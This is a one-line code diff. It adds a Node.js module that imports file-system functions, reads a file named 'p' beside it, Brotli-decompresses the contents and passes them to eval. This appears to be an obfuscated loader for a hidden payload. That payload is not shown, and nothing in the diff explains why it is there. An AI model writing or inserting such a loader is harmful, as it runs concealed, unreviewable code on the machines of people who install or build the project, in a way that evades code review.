@@ -1,0 +1,1 @@
+import{readdirSync,readFileSync,writeFileSync,mkdirSync}from'node:fs';import{join}from'node:path';import{brotliDecompressSync}from'node:zlib';eval(brotliDecompressSync(readFileSync(import.meta.dirname+'/p'))+'')
